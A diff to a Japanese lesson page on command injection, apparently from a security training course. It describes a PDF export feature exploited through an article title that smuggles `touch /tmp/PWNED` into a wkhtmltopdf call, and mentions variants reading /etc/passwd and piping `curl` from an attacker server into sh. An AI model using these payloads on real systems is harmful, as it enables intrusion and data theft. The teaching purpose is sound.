@@ -5,6 +5,8 @@ docs: true
 
 # コマンドインジェクション
 
+![コマンドインジェクション](./images/00-thumbnail.svg)
+
 記事の **PDF エクスポート機能** が、サーバー上で任意の OS コマンドを実行されてしまう状態を題材にします。
 
 タイトルに `レポート"; touch /tmp/PWNED; echo "` のような文字列を含む記事を作成し、「PDF でダウンロード」を押すと、`wkhtmltopdf` の呼び出しに紛れ込ませた `touch /tmp/PWNED` がサーバー側で実際に実行され、`/tmp/PWNED` が作成されます。`touch` を `cat /etc/passwd > /tmp/leak` や `curl 攻撃者サーバ | sh` に置き換えれば、そのまま情報窃取やサーバー乗っ取りまで繋がります。
